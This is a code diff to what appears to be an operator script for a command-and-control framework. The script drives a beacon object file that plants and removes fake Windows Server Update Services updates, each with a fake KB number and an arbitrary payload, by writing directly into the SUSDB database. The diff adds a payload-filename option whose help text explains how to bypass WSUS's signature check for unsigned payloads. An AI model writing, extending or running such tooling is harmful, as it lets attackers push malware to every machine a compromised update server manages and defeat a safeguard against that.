@@ -74,14 +74,16 @@ cmd_create.addArgString("kb", true, "Fake KB article number (can be empty: \"\")
 cmd_create.addArgFlagString("-pipe", "pipe", "WID named pipe path (default: \\\\.\\pipe\\MICROSOFT##WID\\tsql\\query)", "");
 cmd_create.addArgFlagString("-db", "db", "Database name (default: SUSDB)", "");
 
+cmd_create.addArgFlagString("-name", "name", "Staged payload filename (default: wuagent.exe; use wuagent.txt to skip the WSUS server-side signature check for unsigned payloads)", "");
 cmd_create.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
     let payload = parsed_json["payload"] || "";
     let args    = parsed_json["args"]    || "";
     let title   = parsed_json["title"]   || "";
     let kb      = parsed_json["kb"]      || "";
+    let name    = parsed_json["name"]    || "";
     let pipe    = parsed_json["pipe"]    || "";
     let db      = parsed_json["db"]      || "";
-    let bof_params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr,cstr", ["create", pipe, db, payload, args, title, kb]);
+    let bof_params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr,cstr,cstr", ["create", pipe, db, payload, args, title, kb, name]);
     let bof_path = ax.script_dir() + "wsusbof." + ax.arch(id) + ".o";
     ax.execute_alias(id, cmdline, `execute bof "${bof_path}" ${bof_params}`, "Task: wsusbof create");
 });
@@ -145,14 +147,16 @@ cmd_delete.addArgFlagString("-keepgroup", "keepgroup", "1 = keep the target grou
 cmd_delete.addArgFlagString("-pipe", "pipe", "WID named pipe path (default: \\\\.\\pipe\\MICROSOFT##WID\\tsql\\query)", "");
 cmd_delete.addArgFlagString("-db", "db", "Database name (default: SUSDB)", "");
 
+cmd_delete.addArgFlagString("-name", "name", "Staged payload filename to remove (must match wsusbof_create)", "");
 cmd_delete.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
     let updateid = parsed_json["updateid"] || "";
     let computer = parsed_json["computer"] || "";
     let group    = parsed_json["group"]    || "";
     let keep     = parsed_json["keepgroup"] || "";
+    let name     = parsed_json["name"]     || "";
     let pipe     = parsed_json["pipe"]     || "";
     let db       = parsed_json["db"]       || "";
-    let bof_params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr,cstr", ["delete", pipe, db, updateid, computer, group, keep]);
+    let bof_params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr,cstr,cstr", ["delete", pipe, db, updateid, computer, group, keep, name]);
     let bof_path = ax.script_dir() + "wsusbof." + ax.arch(id) + ".o";
     ax.execute_alias(id, cmdline, `execute bof "${bof_path}" ${bof_params}`, "Task: wsusbof delete");
 });
